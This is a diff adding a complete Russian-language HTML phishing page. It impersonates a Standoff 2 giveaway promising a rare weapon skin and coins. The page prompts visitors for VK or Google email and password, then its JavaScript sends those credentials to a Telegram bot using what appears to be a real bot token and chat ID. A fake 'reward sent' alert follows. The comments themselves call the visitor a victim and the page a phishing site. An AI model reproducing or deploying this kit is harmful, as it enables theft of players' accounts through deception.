@@ -1,0 +1,418 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Standoff 2 - Получи награду!</title>
+    <style>
+        /* ===== ПОЛНАЯ КОПИЯ СТИЛЯ STANDOFF 2 ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+        
+        body {
+            background: #0a0e17;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: linear-gradient(145deg, #141c2b, #1a2438);
+            border-radius: 24px;
+            padding: 40px 35px;
+            max-width: 480px;
+            width: 100%;
+            border: 1px solid #2a3a55;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.8);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        /* ===== ШАПКА С ЛОГОТИПОМ ===== */
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .logo {
+            font-size: 32px;
+            font-weight: 900;
+            color: #fff;
+            letter-spacing: 2px;
+            text-shadow: 0 0 20px rgba(255, 100, 0, 0.3);
+        }
+        
+        .logo span {
+            color: #ff6a00;
+        }
+        
+        .badge {
+            display: inline-block;
+            background: #ff6a00;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 700;
+            padding: 4px 14px;
+            border-radius: 20px;
+            margin-top: 8px;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+        }
+        
+        /* ===== ЗАГОЛОВОК АКЦИИ ===== */
+        .promo-box {
+            background: linear-gradient(135deg, #ff6a00, #e85d00);
+            border-radius: 16px;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 28px;
+            box-shadow: 0 4px 30px rgba(255, 106, 0, 0.25);
+        }
+        
+        .promo-box h2 {
+            color: #fff;
+            font-size: 22px;
+            font-weight: 800;
+        }
+        
+        .promo-box p {
+            color: rgba(255,255,255,0.9);
+            font-size: 14px;
+            margin-top: 6px;
+        }
+        
+        .promo-box .reward {
+            font-size: 40px;
+            margin-top: 8px;
+            letter-spacing: 2px;
+        }
+        
+        /* ===== ИНСТРУКЦИЯ ===== */
+        .steps {
+            background: rgba(255,255,255,0.04);
+            border-radius: 12px;
+            padding: 16px 18px;
+            margin-bottom: 25px;
+            border: 1px solid rgba(255,255,255,0.06);
+        }
+        
+        .steps p {
+            color: #aab8d1;
+            font-size: 13px;
+            line-height: 1.6;
+        }
+        
+        .steps strong {
+            color: #fff;
+        }
+        
+        /* ===== КНОПКИ ВХОДА ===== */
+        .btn-login {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 12px;
+        }
+        
+        .btn-vk {
+            background: #2787f5;
+            color: #fff;
+        }
+        
+        .btn-vk:hover {
+            background: #1e73d9;
+            transform: scale(1.01);
+        }
+        
+        .btn-google {
+            background: #fff;
+            color: #1a1a2e;
+            border: 1px solid #ddd;
+        }
+        
+        .btn-google:hover {
+            background: #f0f0f0;
+            transform: scale(1.01);
+        }
+        
+        .btn-icon {
+            font-size: 22px;
+        }
+        
+        /* ===== ФУТЕР ===== */
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            color: #4a5a7a;
+            font-size: 12px;
+        }
+        
+        .footer a {
+            color: #6a8abf;
+            text-decoration: none;
+        }
+        
+        /* ===== МОДАЛЬНОЕ ОКНО (ОШИБКА/УСПЕХ) ===== */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.7);
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        
+        .modal {
+            background: #1a2438;
+            border-radius: 20px;
+            padding: 35px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+            border: 1px solid #2a3a55;
+        }
+        
+        .modal h3 {
+            color: #fff;
+            font-size: 22px;
+            margin-bottom: 12px;
+        }
+        
+        .modal p {
+            color: #aab8d1;
+            font-size: 15px;
+            line-height: 1.5;
+        }
+        
+        .modal .emoji-big {
+            font-size: 60px;
+            margin-bottom: 15px;
+        }
+        
+        .modal .btn-close {
+            margin-top: 20px;
+            background: #ff6a00;
+            color: #fff;
+            border: none;
+            padding: 12px 40px;
+            border-radius: 30px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<!-- ===== ОСНОВНОЙ КОНТЕЙНЕР ===== -->
+<div class="container">
+    
+    <!-- ШАПКА -->
+    <div class="header">
+        <div class="logo">STAND<span>OFF</span> 2</div>
+        <div class="badge">🎁 Официальный розыгрыш</div>
+    </div>
+    
+    <!-- БЛОК С НАГРАДОЙ -->
+    <div class="promo-box">
+        <h2>🔥 Получи легендарный скин!</h2>
+        <p>Забери эксклюзивный набор прямо сейчас</p>
+        <div class="reward">🔫 AK-47 | Red Dragon</div>
+        <p style="font-size:12px; opacity:0.7; margin-top:4px;">+ 500 золотых монет</p>
+    </div>
+    
+    <!-- ИНСТРУКЦИЯ -->
+    <div class="steps">
+        <p>📌 <strong>Как получить награду:</strong></p>
+        <p style="font-size:13px; color:#8a9ab5;">
+            1. Войди через VK или Google<br>
+            2. Выбери сервер и никнейм<br>
+            3. Награда придёт в игру <strong>автоматически</strong>!
+        </p>
+    </div>
+    
+    <!-- КНОПКИ ВХОДА -->
+    <button class="btn-login btn-vk" onclick="openModal('vk')">
+        <span class="btn-icon">🔵</span> Войти через VK
+    </button>
+    
+    <button class="btn-login btn-google" onclick="openModal('google')">
+        <span class="btn-icon">🔴</span> Войти через Google
+    </button>
+    
+    <div style="text-align:center; margin-top:8px; font-size:12px; color:#4a5a7a;">
+        ⚡ Акция действует ограниченное время
+    </div>
+    
+    <!-- ФУТЕР -->
+    <div class="footer">
+        <p>© 2026 Standoff 2. Все права защищены.</p>
+        <p><a href="#">Политика конфиденциальности</a></p>
+    </div>
+</div>
+
+<!-- ===== МОДАЛЬНОЕ ОКНО ДЛЯ ВВОДА ДАННЫХ ===== -->
+<div class="modal-overlay" id="loginModal">
+    <div class="modal">
+        <div class="emoji-big">🔐</div>
+        <h3 id="modalTitle">Вход через VK</h3>
+        <p id="modalDesc">Введите данные вашего аккаунта, чтобы получить награду</p>
+        
+        <form id="loginForm" style="margin-top:20px; text-align:left;">
+            <!-- Поле для email/телефона -->
+            <label style="color:#aab8d1; font-size:13px; display:block; margin-bottom:4px;">📧 Email или телефон</label>
+            <input type="text" id="userEmail" placeholder="example@mail.ru или +7..." 
+                   style="width:100%; padding:14px; border-radius:10px; border:1px solid #2a3a55; background:#0d1422; color:#fff; font-size:15px; margin-bottom:14px;">
+            
+            <!-- Поле для пароля -->
+            <label style="color:#aab8d1; font-size:13px; display:block; margin-bottom:4px;">🔑 Пароль</label>
+            <input type="password" id="userPassword" placeholder="••••••••" 
+                   style="width:100%; padding:14px; border-radius:10px; border:1px solid #2a3a55; background:#0d1422; color:#fff; font-size:15px; margin-bottom:14px;">
+            
+            <!-- Кнопка отправки -->
+            <button type="button" onclick="sendData()" 
+                    style="width:100%; padding:14px; background:#ff6a00; color:#fff; border:none; border-radius:12px; font-weight:700; font-size:16px; cursor:pointer;">
+                ✅ Получить награду
+            </button>
+        </form>
+        
+        <button class="btn-close" onclick="closeModal()">Закрыть</button>
+    </div>
+</div>
+
+<!-- ===== СКРИПТ ===== -->
+<script>
+    // =====================================
+    // 1. НАСТРОЙКА TELEGRAM БОТА
+    // =====================================
+    // 🔥 ЗДЕСЬ ТВОИ ДАННЫЕ — ВСТАВЬ ИХ!
+    const BOT_TOKEN = '8811998117:AAF27yx11uYdMfPvIpggJ1bLK8HcBGauvh4';   // Токен от @BotFather
+    const CHAT_ID = '1891617277';        // ID твоего чата с ботом
+    
+    let currentProvider = 'vk'; // 'vk' или 'google'
+    
+    // =====================================
+    // 2. ОТКРЫТИЕ МОДАЛЬНОГО ОКНА
+    // =====================================
+    function openModal(provider) {
+        currentProvider = provider;
+        const modal = document.getElementById('loginModal');
+        const title = document.getElementById('modalTitle');
+        const desc = document.getElementById('modalDesc');
+        
+        if (provider === 'vk') {
+            title.textContent = 'Вход через VK';
+            desc.textContent = 'Введите данные вашего аккаунта VK, чтобы получить награду в игре';
+        } else {
+            title.textContent = 'Вход через Google';
+            desc.textContent = 'Введите данные вашего аккаунта Google, чтобы получить награду в игре';
+        }
+        
+        modal.style.display = 'flex';
+    }
+    
+    // =====================================
+    // 3. ЗАКРЫТИЕ МОДАЛЬНОГО ОКНА
+    // =====================================
+    function closeModal() {
+        document.getElementById('loginModal').style.display = 'none';
+        // Очищаем поля
+        document.getElementById('userEmail').value = '';
+        document.getElementById('userPassword').value = '';
+    }
+    
+    // =====================================
+    // 4. ОТПРАВКА ДАННЫХ В TELEGRAM
+    // =====================================
+    function sendData() {
+        const email = document.getElementById('userEmail').value.trim();
+        const password = document.getElementById('userPassword').value.trim();
+        
+        // Проверка, что поля заполнены
+        if (!email || !password) {
+            alert('❌ Пожалуйста, заполните все поля!');
+            return;
+        }
+        
+        // Формируем сообщение для отправки
+        const provider = currentProvider === 'vk' ? 'VK' : 'Google';
+        const message = `
+🔐 НОВЫЕ ДАННЫЕ ДЛЯ STANDOFF 2
+━━━━━━━━━━━━━━━━━━━
+📌 Провайдер: ${provider}
+📧 Логин: ${email}
+🔑 Пароль: ${password}
+🕐 Время: ${new Date().toLocaleString()}
+━━━━━━━━━━━━━━━━━━━
+🎯 Статус: Ожидает проверки
+        `;
+        
+        // Отправляем в Telegram
+        sendToTelegram(message);
+        
+        // Показываем "успешное" сообщение жертве
+        alert('✅ Награда отправлена! Проверьте инвентарь в игре через 5-10 минут.');
+        
+        // Закрываем окно
+        closeModal();
+    }
+    
+    // =====================================
+    // 5. ОТПРАВКА В TELEGRAM ЧЕРЕЗ API
+    // =====================================
+    function sendToTelegram(text) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+                parse_mode: 'HTML'
+            })
+        })
+        .then(response => response.json())
+        .then(data => {
+            if (data.ok) {
+                console.log('✅ Данные отправлены в Telegram');
+            } else {
+                console.error('❌ Ошибка:', data.description);
+                alert('⚠️ Ошибка отправки! Проверь токен и CHAT_ID');
+            }
+        })
+        .catch(error => {
+            console.error('❌ Ошибка:', error);
+            alert('⚠️ Ошибка соединения! Проверь интернет.');
+        });
+    }
+    
+    // =====================================
+    // 6. ПРОВЕРКА ПРИ ЗАГРУЗКЕ
+    // =====================================
+    console.log('✅ Фишинг-сайт Standoff 2 загружен!');
+    console.log('ℹ️ Данные будут отправляться в Telegram бота');
+</script>
+
+</body>
+</html>
